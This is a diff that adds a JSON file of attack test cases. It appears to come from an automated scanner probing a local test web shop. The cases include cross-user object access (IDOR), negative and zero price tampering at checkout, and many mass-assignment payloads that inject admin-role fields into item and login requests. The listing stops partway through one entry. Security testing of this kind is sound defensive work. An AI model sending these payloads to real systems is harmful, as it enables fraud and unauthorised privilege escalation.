@@ -1,0 +1,1588 @@
+[
+  {
+    "id": "bola-1",
+    "vuln_class": "bola",
+    "description": "Cross-user access: attacker reads victim's object at GET /item. object addressed by id; owner check may be missing",
+    "steps": [
+      {
+        "endpoint": {
+          "method": "GET",
+          "path": "/item",
+          "params": [
+            "id"
+          ],
+          "body_fields": [],
+          "is_object_ref": true,
+          "examples": [
+            {
+              "url": "http://localhost:9097/item?id=21",
+              "status": 200,
+              "request_body": null,
+              "response_body": "<!DOCTYPE html>\n<html lang=\"en\">\n<head>\n\n  <!-- Basic Page Needs\n  ================================================== -->\n  <meta charset=\"utf-8\">\n  <title>Yem Yem Supermarket</title>\n\n  <!-- Mobile Specific Metas\n  ================================================== -->\n  <meta http-equiv=\"X-UA-Compatible\" content=\"IE=edge\">\n  <meta name=\"description\" content=\"Yem-Yem Supermarket\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1.0, maximum-scale=5.0\">\n  <meta name=\"author\" c\u2026"
+            },
+            {
+              "url": "http://localhost:9097/item?id=34",
+              "status": 200,
+              "request_body": null,
+              "response_body": "<!DOCTYPE html>\n<html lang=\"en\">\n<head>\n\n  <!-- Basic Page Needs\n  ================================================== -->\n  <meta charset=\"utf-8\">\n  <title>Yem Yem Supermarket</title>\n\n  <!-- Mobile Specific Metas\n  ================================================== -->\n  <meta http-equiv=\"X-UA-Compatible\" content=\"IE=edge\">\n  <meta name=\"description\" content=\"Yem-Yem Supermarket\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1.0, maximum-scale=5.0\">\n  <meta name=\"author\" c\u2026"
+            },
+            {
+              "url": "http://localhost:9097/item?id=31",
+              "status": 200,
+              "request_body": null,
+              "response_body": "<!DOCTYPE html>\n<html lang=\"en\">\n<head>\n\n  <!-- Basic Page Needs\n  ================================================== -->\n  <meta charset=\"utf-8\">\n  <title>Yem Yem Supermarket</title>\n\n  <!-- Mobile Specific Metas\n  ================================================== -->\n  <meta http-equiv=\"X-UA-Compatible\" content=\"IE=edge\">\n  <meta name=\"description\" content=\"Yem-Yem Supermarket\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1.0, maximum-scale=5.0\">\n  <meta name=\"author\" c\u2026"
+            }
+          ]
+        },
+        "depends_on": [],
+        "extracts": {}
+      }
+    ],
+    "mutation": {
+      "type": "cross_user_object_access",
+      "endpoint": "GET /item",
+      "method": "GET",
+      "path": "/item",
+      "id_source": "victim",
+      "run_as": "attacker",
+      "owner": "victim"
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "write-idor-1",
+    "vuln_class": "write_idor",
+    "description": "Cross-user write: attacker modifies victim's object at PUT /item. object modified by id; owner check may be missing",
+    "steps": [
+      {
+        "endpoint": {
+          "method": "GET",
+          "path": "/item",
+          "params": [
+            "id"
+          ],
+          "body_fields": [],
+          "is_object_ref": true,
+          "examples": [
+            {
+              "url": "http://localhost:9097/item?id=21",
+              "status": 200,
+              "request_body": null,
+              "response_body": "<!DOCTYPE html>\n<html lang=\"en\">\n<head>\n\n  <!-- Basic Page Needs\n  ================================================== -->\n  <meta charset=\"utf-8\">\n  <title>Yem Yem Supermarket</title>\n\n  <!-- Mobile Specific Metas\n  ================================================== -->\n  <meta http-equiv=\"X-UA-Compatible\" content=\"IE=edge\">\n  <meta name=\"description\" content=\"Yem-Yem Supermarket\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1.0, maximum-scale=5.0\">\n  <meta name=\"author\" c\u2026"
+            },
+            {
+              "url": "http://localhost:9097/item?id=34",
+              "status": 200,
+              "request_body": null,
+              "response_body": "<!DOCTYPE html>\n<html lang=\"en\">\n<head>\n\n  <!-- Basic Page Needs\n  ================================================== -->\n  <meta charset=\"utf-8\">\n  <title>Yem Yem Supermarket</title>\n\n  <!-- Mobile Specific Metas\n  ================================================== -->\n  <meta http-equiv=\"X-UA-Compatible\" content=\"IE=edge\">\n  <meta name=\"description\" content=\"Yem-Yem Supermarket\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1.0, maximum-scale=5.0\">\n  <meta name=\"author\" c\u2026"
+            },
+            {
+              "url": "http://localhost:9097/item?id=31",
+              "status": 200,
+              "request_body": null,
+              "response_body": "<!DOCTYPE html>\n<html lang=\"en\">\n<head>\n\n  <!-- Basic Page Needs\n  ================================================== -->\n  <meta charset=\"utf-8\">\n  <title>Yem Yem Supermarket</title>\n\n  <!-- Mobile Specific Metas\n  ================================================== -->\n  <meta http-equiv=\"X-UA-Compatible\" content=\"IE=edge\">\n  <meta name=\"description\" content=\"Yem-Yem Supermarket\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1.0, maximum-scale=5.0\">\n  <meta name=\"author\" c\u2026"
+            }
+          ]
+        },
+        "depends_on": [],
+        "extracts": {}
+      }
+    ],
+    "mutation": {
+      "type": "cross_user_object_write",
+      "endpoint": "PUT /item",
+      "method": "PUT",
+      "path": "/item",
+      "id_source": "victim",
+      "run_as": "attacker",
+      "owner": "victim",
+      "object_id": null,
+      "write_field": null,
+      "id_in": "path",
+      "id_field": null,
+      "body_template": null,
+      "body_format": null,
+      "read_path": null,
+      "read_field": null
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "logic-1",
+    "vuln_class": "logic_param",
+    "description": "Set 'price' to -1 and complete the order; expect the invariant to hold but it may not.",
+    "steps": [],
+    "mutation": {
+      "type": "invariant_violation",
+      "field": "price",
+      "value": -1,
+      "plan": [
+        {
+          "name": "reset_cart",
+          "method": "GET",
+          "path": "/cart-remove-item?id=19",
+          "identity": "attacker"
+        },
+        {
+          "name": "shop",
+          "method": "GET",
+          "path": "/item?id=19",
+          "identity": "attacker",
+          "extract": {
+            "tok": "html_input:token"
+          }
+        },
+        {
+          "name": "add",
+          "method": "POST",
+          "path": "/item?id=19",
+          "form": true,
+          "identity": "attacker",
+          "mutable_field": "price",
+          "body": {
+            "cart": "Add to Cart",
+            "id": 19,
+            "title": "Fresh Produce, Baby Peeled Carrots, 1lb Bag",
+            "price": 1.17,
+            "description": "Baby peeled carrots, 1lb bag",
+            "category": "Fresh Produce",
+            "quantity": 1,
+            "image": "views/images/product.jpg",
+            "token": "${tok}"
+          }
+        },
+        {
+          "name": "checkout",
+          "method": "GET",
+          "path": "/cart",
+          "identity": "attacker",
+          "observe": true,
+          "totals": true
+        }
+      ],
+      "invariant": {
+        "field": "price",
+        "op": ">=",
+        "value": 1
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "logic-2",
+    "vuln_class": "logic_param",
+    "description": "Set 'price' to 0 and complete the order; expect the invariant to hold but it may not.",
+    "steps": [],
+    "mutation": {
+      "type": "invariant_violation",
+      "field": "price",
+      "value": 0,
+      "plan": [
+        {
+          "name": "reset_cart",
+          "method": "GET",
+          "path": "/cart-remove-item?id=19",
+          "identity": "attacker"
+        },
+        {
+          "name": "shop",
+          "method": "GET",
+          "path": "/item?id=19",
+          "identity": "attacker",
+          "extract": {
+            "tok": "html_input:token"
+          }
+        },
+        {
+          "name": "add",
+          "method": "POST",
+          "path": "/item?id=19",
+          "form": true,
+          "identity": "attacker",
+          "mutable_field": "price",
+          "body": {
+            "cart": "Add to Cart",
+            "id": 19,
+            "title": "Fresh Produce, Baby Peeled Carrots, 1lb Bag",
+            "price": 1.17,
+            "description": "Baby peeled carrots, 1lb bag",
+            "category": "Fresh Produce",
+            "quantity": 1,
+            "image": "views/images/product.jpg",
+            "token": "${tok}"
+          }
+        },
+        {
+          "name": "checkout",
+          "method": "GET",
+          "path": "/cart",
+          "identity": "attacker",
+          "observe": true,
+          "totals": true
+        }
+      ],
+      "invariant": {
+        "field": "price",
+        "op": ">=",
+        "value": 1
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "logic-3",
+    "vuln_class": "logic_param",
+    "description": "Set 'price' to -999 and complete the order; expect the invariant to hold but it may not.",
+    "steps": [],
+    "mutation": {
+      "type": "invariant_violation",
+      "field": "price",
+      "value": -999,
+      "plan": [
+        {
+          "name": "reset_cart",
+          "method": "GET",
+          "path": "/cart-remove-item?id=19",
+          "identity": "attacker"
+        },
+        {
+          "name": "shop",
+          "method": "GET",
+          "path": "/item?id=19",
+          "identity": "attacker",
+          "extract": {
+            "tok": "html_input:token"
+          }
+        },
+        {
+          "name": "add",
+          "method": "POST",
+          "path": "/item?id=19",
+          "form": true,
+          "identity": "attacker",
+          "mutable_field": "price",
+          "body": {
+            "cart": "Add to Cart",
+            "id": 19,
+            "title": "Fresh Produce, Baby Peeled Carrots, 1lb Bag",
+            "price": 1.17,
+            "description": "Baby peeled carrots, 1lb bag",
+            "category": "Fresh Produce",
+            "quantity": 1,
+            "image": "views/images/product.jpg",
+            "token": "${tok}"
+          }
+        },
+        {
+          "name": "checkout",
+          "method": "GET",
+          "path": "/cart",
+          "identity": "attacker",
+          "observe": true,
+          "totals": true
+        }
+      ],
+      "invariant": {
+        "field": "price",
+        "op": ">=",
+        "value": 1
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "massassign-1",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /item?id=19 with unsolicited role='admin'.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/item?id=19",
+      "method": "POST",
+      "injected_field": {
+        "name": "role",
+        "value": "admin"
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/item?id=19",
+          "body": {
+            "cart": "x",
+            "id": "x",
+            "title": "x",
+            "price": "x",
+            "description": "x",
+            "category": "x",
+            "quantity": "x",
+            "image": "x",
+            "token": "x",
+            "role": "admin"
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "role",
+        "equals": "admin"
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "massassign-2",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /item?id=19 with unsolicited isAdmin=True.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/item?id=19",
+      "method": "POST",
+      "injected_field": {
+        "name": "isAdmin",
+        "value": true
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/item?id=19",
+          "body": {
+            "cart": "x",
+            "id": "x",
+            "title": "x",
+            "price": "x",
+            "description": "x",
+            "category": "x",
+            "quantity": "x",
+            "image": "x",
+            "token": "x",
+            "isAdmin": true
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "isAdmin",
+        "equals": true
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "massassign-3",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /item?id=19 with unsolicited admin=True.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/item?id=19",
+      "method": "POST",
+      "injected_field": {
+        "name": "admin",
+        "value": true
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/item?id=19",
+          "body": {
+            "cart": "x",
+            "id": "x",
+            "title": "x",
+            "price": "x",
+            "description": "x",
+            "category": "x",
+            "quantity": "x",
+            "image": "x",
+            "token": "x",
+            "admin": true
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "admin",
+        "equals": true
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "massassign-4",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /item?id=19 with unsolicited role='administrator'.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/item?id=19",
+      "method": "POST",
+      "injected_field": {
+        "name": "role",
+        "value": "administrator"
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/item?id=19",
+          "body": {
+            "cart": "x",
+            "id": "x",
+            "title": "x",
+            "price": "x",
+            "description": "x",
+            "category": "x",
+            "quantity": "x",
+            "image": "x",
+            "token": "x",
+            "role": "administrator"
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "role",
+        "equals": "administrator"
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "massassign-5",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /item?id=19 with unsolicited role='superadmin'.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/item?id=19",
+      "method": "POST",
+      "injected_field": {
+        "name": "role",
+        "value": "superadmin"
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/item?id=19",
+          "body": {
+            "cart": "x",
+            "id": "x",
+            "title": "x",
+            "price": "x",
+            "description": "x",
+            "category": "x",
+            "quantity": "x",
+            "image": "x",
+            "token": "x",
+            "role": "superadmin"
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "role",
+        "equals": "superadmin"
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "massassign-6",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /item?id=19 with unsolicited isAdmin=1.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/item?id=19",
+      "method": "POST",
+      "injected_field": {
+        "name": "isAdmin",
+        "value": 1
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/item?id=19",
+          "body": {
+            "cart": "x",
+            "id": "x",
+            "title": "x",
+            "price": "x",
+            "description": "x",
+            "category": "x",
+            "quantity": "x",
+            "image": "x",
+            "token": "x",
+            "isAdmin": 1
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "isAdmin",
+        "equals": 1
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "massassign-7",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /item?id=19 with unsolicited is_admin=True.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/item?id=19",
+      "method": "POST",
+      "injected_field": {
+        "name": "is_admin",
+        "value": true
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/item?id=19",
+          "body": {
+            "cart": "x",
+            "id": "x",
+            "title": "x",
+            "price": "x",
+            "description": "x",
+            "category": "x",
+            "quantity": "x",
+            "image": "x",
+            "token": "x",
+            "is_admin": true
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "is_admin",
+        "equals": true
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "massassign-8",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /item?id=19 with unsolicited userType='admin'.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/item?id=19",
+      "method": "POST",
+      "injected_field": {
+        "name": "userType",
+        "value": "admin"
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/item?id=19",
+          "body": {
+            "cart": "x",
+            "id": "x",
+            "title": "x",
+            "price": "x",
+            "description": "x",
+            "category": "x",
+            "quantity": "x",
+            "image": "x",
+            "token": "x",
+            "userType": "admin"
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "userType",
+        "equals": "admin"
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "massassign-9",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /item?id=19 with unsolicited type='admin'.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/item?id=19",
+      "method": "POST",
+      "injected_field": {
+        "name": "type",
+        "value": "admin"
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/item?id=19",
+          "body": {
+            "cart": "x",
+            "id": "x",
+            "title": "x",
+            "price": "x",
+            "description": "x",
+            "category": "x",
+            "quantity": "x",
+            "image": "x",
+            "token": "x",
+            "type": "admin"
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "type",
+        "equals": "admin"
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "massassign-10",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /item?id=19 with unsolicited role='ROLE_ADMIN'.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/item?id=19",
+      "method": "POST",
+      "injected_field": {
+        "name": "role",
+        "value": "ROLE_ADMIN"
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/item?id=19",
+          "body": {
+            "cart": "x",
+            "id": "x",
+            "title": "x",
+            "price": "x",
+            "description": "x",
+            "category": "x",
+            "quantity": "x",
+            "image": "x",
+            "token": "x",
+            "role": "ROLE_ADMIN"
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "role",
+        "equals": "ROLE_ADMIN"
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "massassign-11",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /item?id=19 with unsolicited role=1.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/item?id=19",
+      "method": "POST",
+      "injected_field": {
+        "name": "role",
+        "value": 1
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/item?id=19",
+          "body": {
+            "cart": "x",
+            "id": "x",
+            "title": "x",
+            "price": "x",
+            "description": "x",
+            "category": "x",
+            "quantity": "x",
+            "image": "x",
+            "token": "x",
+            "role": 1
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "role",
+        "equals": 1
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "massassign-12",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /item?id=19 with unsolicited roleId=1.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/item?id=19",
+      "method": "POST",
+      "injected_field": {
+        "name": "roleId",
+        "value": 1
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/item?id=19",
+          "body": {
+            "cart": "x",
+            "id": "x",
+            "title": "x",
+            "price": "x",
+            "description": "x",
+            "category": "x",
+            "quantity": "x",
+            "image": "x",
+            "token": "x",
+            "roleId": 1
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "roleId",
+        "equals": 1
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "massassign-13",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /item?id=19 with unsolicited role_id=1.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/item?id=19",
+      "method": "POST",
+      "injected_field": {
+        "name": "role_id",
+        "value": 1
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/item?id=19",
+          "body": {
+            "cart": "x",
+            "id": "x",
+            "title": "x",
+            "price": "x",
+            "description": "x",
+            "category": "x",
+            "quantity": "x",
+            "image": "x",
+            "token": "x",
+            "role_id": 1
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "role_id",
+        "equals": 1
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "massassign-14",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /item?id=19 with unsolicited roles='admin'.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/item?id=19",
+      "method": "POST",
+      "injected_field": {
+        "name": "roles",
+        "value": "admin"
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/item?id=19",
+          "body": {
+            "cart": "x",
+            "id": "x",
+            "title": "x",
+            "price": "x",
+            "description": "x",
+            "category": "x",
+            "quantity": "x",
+            "image": "x",
+            "token": "x",
+            "roles": "admin"
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "roles",
+        "equals": "admin"
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "massassign-15",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /item?id=19 with unsolicited authority='ROLE_ADMIN'.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/item?id=19",
+      "method": "POST",
+      "injected_field": {
+        "name": "authority",
+        "value": "ROLE_ADMIN"
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/item?id=19",
+          "body": {
+            "cart": "x",
+            "id": "x",
+            "title": "x",
+            "price": "x",
+            "description": "x",
+            "category": "x",
+            "quantity": "x",
+            "image": "x",
+            "token": "x",
+            "authority": "ROLE_ADMIN"
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "authority",
+        "equals": "ROLE_ADMIN"
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "massassign-16",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /login with unsolicited role='admin'.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/login",
+      "method": "POST",
+      "injected_field": {
+        "name": "role",
+        "value": "admin"
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/login",
+          "body": {
+            "email": "x",
+            "role": "admin"
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "role",
+        "equals": "admin"
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "massassign-17",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /login with unsolicited isAdmin=True.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/login",
+      "method": "POST",
+      "injected_field": {
+        "name": "isAdmin",
+        "value": true
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/login",
+          "body": {
+            "email": "x",
+            "isAdmin": true
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "isAdmin",
+        "equals": true
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "massassign-18",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /login with unsolicited admin=True.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/login",
+      "method": "POST",
+      "injected_field": {
+        "name": "admin",
+        "value": true
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/login",
+          "body": {
+            "email": "x",
+            "admin": true
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "admin",
+        "equals": true
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "massassign-19",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /login with unsolicited role='administrator'.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/login",
+      "method": "POST",
+      "injected_field": {
+        "name": "role",
+        "value": "administrator"
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/login",
+          "body": {
+            "email": "x",
+            "role": "administrator"
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "role",
+        "equals": "administrator"
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "massassign-20",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /login with unsolicited role='superadmin'.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/login",
+      "method": "POST",
+      "injected_field": {
+        "name": "role",
+        "value": "superadmin"
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/login",
+          "body": {
+            "email": "x",
+            "role": "superadmin"
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "role",
+        "equals": "superadmin"
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "massassign-21",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /login with unsolicited isAdmin=1.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/login",
+      "method": "POST",
+      "injected_field": {
+        "name": "isAdmin",
+        "value": 1
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/login",
+          "body": {
+            "email": "x",
+            "isAdmin": 1
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "isAdmin",
+        "equals": 1
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "massassign-22",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /login with unsolicited is_admin=True.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/login",
+      "method": "POST",
+      "injected_field": {
+        "name": "is_admin",
+        "value": true
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/login",
+          "body": {
+            "email": "x",
+            "is_admin": true
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "is_admin",
+        "equals": true
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "massassign-23",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /login with unsolicited userType='admin'.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/login",
+      "method": "POST",
+      "injected_field": {
+        "name": "userType",
+        "value": "admin"
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/login",
+          "body": {
+            "email": "x",
+            "userType": "admin"
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "userType",
+        "equals": "admin"
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "massassign-24",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /login with unsolicited type='admin'.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/login",
+      "method": "POST",
+      "injected_field": {
+        "name": "type",
+        "value": "admin"
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/login",
+          "body": {
+            "email": "x",
+            "type": "admin"
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "type",
+        "equals": "admin"
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "massassign-25",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /login with unsolicited role='ROLE_ADMIN'.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/login",
+      "method": "POST",
+      "injected_field": {
+        "name": "role",
+        "value": "ROLE_ADMIN"
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/login",
+          "body": {
+            "email": "x",
+            "role": "ROLE_ADMIN"
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "role",
+        "equals": "ROLE_ADMIN"
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "massassign-26",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /login with unsolicited role=1.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/login",
+      "method": "POST",
+      "injected_field": {
+        "name": "role",
+        "value": 1
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/login",
+          "body": {
+            "email": "x",
+            "role": 1
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "role",
+        "equals": 1
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "massassign-27",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /login with unsolicited roleId=1.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/login",
+      "method": "POST",
+      "injected_field": {
+        "name": "roleId",
+        "value": 1
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/login",
+          "body": {
+            "email": "x",
+            "roleId": 1
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "roleId",
+        "equals": 1
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "massassign-28",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /login with unsolicited role_id=1.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/login",
+      "method": "POST",
+      "injected_field": {
+        "name": "role_id",
+        "value": 1
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/login",
+          "body": {
+            "email": "x",
+            "role_id": 1
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "role_id",
+        "equals": 1
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "massassign-29",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /login with unsolicited roles='admin'.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/login",
+      "method": "POST",
+      "injected_field": {
+        "name": "roles",
+        "value": "admin"
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/login",
+          "body": {
+            "email": "x",
+            "roles": "admin"
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "roles",
+        "equals": "admin"
+      }
+    },
+    "identity": "attacker",
+    "source": "heuristic"
+  },
+  {
+    "id": "massassign-30",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /login with unsolicited authority='ROLE_ADMIN'.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/login",
+      "method": "POST",
